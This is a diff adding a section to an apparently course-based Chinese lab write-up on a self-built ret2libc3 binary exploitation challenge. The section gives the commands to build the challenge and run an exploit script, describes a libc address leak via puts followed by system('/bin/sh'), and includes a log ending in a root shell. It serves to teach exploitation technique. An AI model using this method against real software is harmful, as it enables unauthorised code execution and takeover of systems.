@@ -336,3 +336,32 @@ PWNED_RET2LIBC2
 ```
 
 注意：shell 执行 `exit` 后，`system` 会返回到 `buf2` 造成 SIGSEGV，这是拿到 shell 之后的预期现象（payload 布局导致），不影响利用成功判定。
+
+
+## 十二、ret2libc3（补充课堂题，自建等价题）
+
+原始实验包没有 ret2libc3 二进制，本节按课件第 59–67 页描述构造等价题（`src/ret2libc3_src/ret2libc3.c`）并复现。
+题目特点：有 `gets` 溢出与 `puts@plt`，但二进制内既没有 `system`、也没有 `/bin/sh`。
+
+```bash
+# 构建等价题（可选；src/bin/ret2libc3 已附带）
+bash src/ret2libc3_src/build.sh
+# 运行 exp：先 puts(puts@got) 泄露 libc 基址，再 system('/bin/sh')
+python3 src/exp/ret2libc3_exp.py
+# 或一键（已包含在 run.sh 默认目标内）
+bash src/run.sh ret2libc3
+```
+
+实测结果（完整日志 `assets/run_ret2libc3.log`）：
+
+```text
+[*] puts@plt = 0x8049060  puts@got = 0x804c014  main = 0x8049215
+[*] offset = 0x6c (108)
+[+] puts@libc = 0xf7da1280, libc base = 0xf7d2e000
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_RET2LIBC3
+[+] ret2libc3：泄露 libc 后调用 system('/bin/sh') 拿到 shell：True
+[exit code: 0]
+```
+
+说明：偏移 108 由 `cyclic(200)` + gdb 实测得到（`EIP=0x62616163`，`cyclic_find=108`）；exp 中带基址页对齐断言与最多 3 次重试。
